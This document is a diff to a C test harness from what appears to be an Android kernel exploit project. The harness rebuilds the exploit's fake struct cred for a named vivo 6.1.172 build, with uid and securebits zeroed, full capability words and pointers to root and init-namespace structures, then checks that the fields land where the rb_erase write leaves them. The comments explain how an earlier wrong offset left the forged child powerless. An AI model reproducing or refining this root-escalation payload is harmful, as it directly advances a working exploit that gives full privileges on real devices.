@@ -3,8 +3,14 @@
  *
  * It reproduces the exploit's fake-cred construction byte for byte, applies
  * the same rb_erase side effect and the same two zero plants, then decodes
- * the result with the layout this build actually has (uid@0x4) and asserts
- * that every field the endgame depends on lands where it must.
+ * the result with the layout this build actually has (the 0xb8 byte struct
+ * cred of the vivo 6.1.145/6.1.172 family: uid@0x8, securebits@0x28,
+ * capability words at 0x2c..0x4c) and asserts that every field the endgame
+ * depends on lands where it must.
+ *
+ * The important new assertion is securebits == 0: the previous profile put
+ * the capability words at 0x28, which wrote FULLCAP over securebits and
+ * set SECBIT_NOROOT - the child then looked like uid 0 and could do nothing.
  *
  * Build: gcc -O2 -o test_credlayout test_credlayout.c
  */
@@ -12,13 +18,18 @@
 #include <stdint.h>
 #include <string.h>
 
-#define CRED_UID_OFF   0x4ULL
-#define CRED_EUID_OFF  0x14ULL
-#define CAP_INH  0x28ULL
-#define CAP_PERM 0x30ULL
-#define CAP_EFF  0x38ULL
-#define CAP_BSET 0x40ULL
-#define CAP_AMB  0x48ULL
+/* The layout the running kernel reports (BTF) for this device. */
+#define CRED_UID_OFF   0x8ULL
+#define CRED_EUID_OFF  0x18ULL
+#define CRED_EGID_OFF  0x1cULL
+#define CRED_FSUID_OFF 0x20ULL
+#define CRED_FSGID_OFF 0x24ULL
+#define SECUREBITS_OFF 0x28ULL
+#define CAP_INH  0x2cULL
+#define CAP_PERM 0x34ULL
+#define CAP_EFF  0x3cULL
+#define CAP_BSET 0x44ULL
+#define CAP_AMB  0x4cULL
 #define CRED_SECURITY 0x78ULL
 #define CRED_USER     0x80ULL
 #define CRED_USER_NS  0x88ULL
@@ -37,6 +48,8 @@ static void check(int cond, const char *what)
 
 static void put64(unsigned char *p, uint64_t v)
 { memcpy(p, &v, 8); }
+static void put32(unsigned char *p, uint32_t v)
+{ memcpy(p, &v, 4); }
 static void build_payload(unsigned char *buf, size_t off,
                           uint64_t parent, uint64_t target)
 {
@@ -63,42 +76,48 @@ int main(void)
     uint64_t init_grp  = 0xffffffc00a2223a8ULL;
     size_t off = (size_t)((V & 0x1fff) + 0x78);
 
-    printf("fake cred layout test (iPA2453, 6.1.172-android14-11)\n");
+    printf("fake cred layout test (iPA2453, 6.1.172-android14-11, cred 0xb8)\n");
 
     /* ---- build, exactly as run_plant() does ------------------------- */
     build_payload(page, off, V + 0x78, target);
-    put64(page + off + 0x18, 0);
-    put64(page + off + 0x20, 0);
-    put64(page + off + 0x28, 0);
+    /* LAY_ZERO4(euid/egid/fsuid/fsgid/securebits) */
+    put32(page + off + CRED_EUID_OFF, 0);
+    put32(page + off + CRED_EGID_OFF, 0);
+    put32(page + off + CRED_FSUID_OFF, 0);
+    put32(page + off + CRED_FSGID_OFF, 0);
+    put32(page + off + SECUREBITS_OFF, 0);
+    /* LAY_WRITE(cap_*) */
     put64(page + off + CAP_INH, FULLCAP);
     put64(page + off + CAP_PERM, FULLCAP);
     put64(page + off + CAP_EFF, FULLCAP);
     put64(page + off + CAP_BSET, FULLCAP);
     put64(page + off + CAP_AMB, FULLCAP);
+    /* LAY_WRITE(security/user/user_ns/ucounts/group_info) */
     put64(page + off + CRED_SECURITY, blob);
-    *(uint64_t *)(page + off + CRED_USER)     = root_user;
-    *(uint64_t *)(page + off + CRED_USER_NS)  = init_uns;
-    *(uint64_t *)(page + off + CRED_UCOUNTS)  = init_ucnt;
-    *(uint64_t *)(page + off + CRED_GROUP)    = init_grp;
+    put64(page + off + CRED_USER, root_user);
+    put64(page + off + CRED_USER_NS, init_uns);
+    put64(page + off + CRED_UCOUNTS, init_ucnt);
+    put64(page + off + CRED_GROUP, init_grp);
 
-    /* ---- rb_erase side effect: parent->rb_right = child -------------- */
+    /* ---- rb_erase side effect --------------------------------------- */
     /* node->__rb_parent_color = V+0x78 (non zero -> parent path),
      * node->rb_right = 0, node->rb_left = target, so rb_erase stores the
-     * child (target) into parent->rb_right, i.e. into offset 0x08. */
+     * child (target) into parent->rb_right, i.e. into offset 0x08 - which
+     * on this layout is the uid|gid word. */
     put64(page + off + 0x08, target);
 
     /* ---- the two zero plants ---------------------------------------- */
-    memset(page + off + CRED_UID_OFF, 0, 8);
-    memset(page + off + CRED_EUID_OFF, 0, 8);
+    memset(page + off + CRED_UID_OFF, 0, 8);   /* uid|gid  */
+    memset(page + off + CRED_EUID_OFF, 0, 8);  /* euid|egid */
 
     /* ---- decode with this build's layout ---------------------------- */
-    check(u32(page + off + 0x04) == 0, "uid == 0");
-    check(u32(page + off + 0x08) == 0, "gid == 0");
-    check(u32(page + off + 0x14) == 0, "euid == 0");
-    check(u32(page + off + 0x18) == 0, "egid == 0");
-    check(u32(page + off + 0x1c) == 0, "fsuid == 0");
-    check(u32(page + off + 0x20) == 0, "fsgid == 0");
-    check(u32(page + off + 0x24) == 0, "securebits == 0");
+    check(u32(page + off + 0x08) == 0, "uid == 0");
+    check(u32(page + off + 0x0c) == 0, "gid == 0");
+    check(u32(page + off + 0x18) == 0, "euid == 0");
+    check(u32(page + off + 0x1c) == 0, "egid == 0");
+    check(u32(page + off + 0x20) == 0, "fsuid == 0");
+    check(u32(page + off + 0x24) == 0, "fsgid == 0");
+    check(u32(page + off + SECUREBITS_OFF) == 0, "securebits == 0");
     check(u64(page + off + CAP_INH)  == FULLCAP, "cap_inheritable == FULLCAP");
     check(u64(page + off + CAP_PERM) == FULLCAP, "cap_permitted == FULLCAP");
     check(u64(page + off + CAP_EFF)  == FULLCAP, "cap_effective == FULLCAP");
@@ -115,14 +134,21 @@ int main(void)
     check(u32(page + off + 0x00) != 0, "node parent pointer is non-zero");
     check(u32(page + off + 0x00) == (uint32_t)(V + 0x78),
           "node parent pointer is the node address (self-parent)");
-    /* The rb_left word holds the destination address; its upper half is
-     * cleared by the fake_euid zero plant, so only the low half survives. */
+    /* The rb_left word holds the destination address. */
     check((uint32_t)u64(page + off + 0x10) == (uint32_t)target,
           "rb_left carries the write target");
 
-    /* uid/euid words must not overlap the rb fields we rely on */
-    check(CRED_EUID_OFF >= 0x10 && CRED_EUID_OFF < 0x18,
-          "euid deliberately shares the rb_left word");
+    /* ---- the shape that the old profile got wrong -------------------- */
+    check(CAP_INH != SECUREBITS_OFF,
+          "the capability words do not land on securebits");
+    check(SECUREBITS_OFF + 4 <= CAP_INH,
+          "securebits ends before cap_inheritable starts");
+    check(CRED_FSGID_OFF + 4 <= SECUREBITS_OFF,
+          "the id block ends before securebits starts");
+    check(CRED_EUID_OFF >= 0x18,
+          "euid is out of the rb_left word on this layout");
+    check(CRED_UID_OFF >= 0x08 && CRED_UID_OFF < 0x10,
+          "uid is in the word rb_erase dirties");
 
     if (failures) { printf("\n%d CHECK(S) FAILED\n", failures); return 1; }
     printf("\nall checks passed\n");
